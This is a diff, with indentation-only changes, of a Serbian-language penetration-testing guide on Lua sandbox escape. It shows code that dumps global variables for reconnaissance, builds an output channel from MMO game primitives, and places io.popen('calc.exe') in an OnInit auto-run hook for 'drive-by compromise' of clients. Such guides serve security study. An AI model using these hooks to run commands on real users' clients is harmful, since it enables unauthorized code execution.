@@ -16,27 +16,27 @@ Ključne ideje:
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
-out("=== DUMPING _G ===")
-for k, v in pairs(_G) do
-out(tostring(k) .. " = " .. tostring(v))
-end
+  out("=== DUMPING _G ===")
+  for k, v in pairs(_G) do
+    out(tostring(k) .. " = " .. tostring(v))
+  end
 end
 ```
 - Ako print() nije dostupan, preusmerite kanale unutar VM-a. Primer iz VM-a za skripte za uređenje stanovanja u MMO igri, gde izlaz za chat radi samo nakon poziva zvuka; sledeće kreira pouzdanu izlaznu funkciju:<sup>[[1]](#references)</sup>
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
--- Some engines require enabling an audio channel before speaking
-H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
-return function(msg)
-H.Say(label or 1, msg)
-end
+  -- Some engines require enabling an audio channel before speaking
+  H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
+  return function(msg)
+    H.Say(label or 1, msg)
+  end
 end
 
 function OnMenu(menuNum)
-if menuNum ~= 3 then return end
-local out = ButlerOut(1)
-dump_globals(out)
+  if menuNum ~= 3 then return end
+  local out = ButlerOut(1)
+  dump_globals(out)
 end
 ```
 Generalizujte ovaj obrazac za svoju metu: svaki textbox, toast, logger ili UI callback koji prihvata stringove može da posluži kao stdout za reconnaissance.
@@ -62,7 +62,7 @@ Napomene:
 Ako host aplikacija prosleđuje skripte klijentima, a VM izlaže auto-run hook-ove (npr. OnInit/OnLoad/OnEnter), postavite svoj payload tamo radi drive-by kompromitovanja čim se skripta učita:<sup>[[1]](#references)</sup>
 ```lua
 function OnInit()
-io.popen("calc.exe") -- or any command
+  io.popen("calc.exe") -- or any command
 end
 ```
 Svaki ekvivalentni callback (OnLoad, OnEnter itd.) generalizuje ovu tehniku kada se skripte automatski prenose i izvršavaju na klijentu.
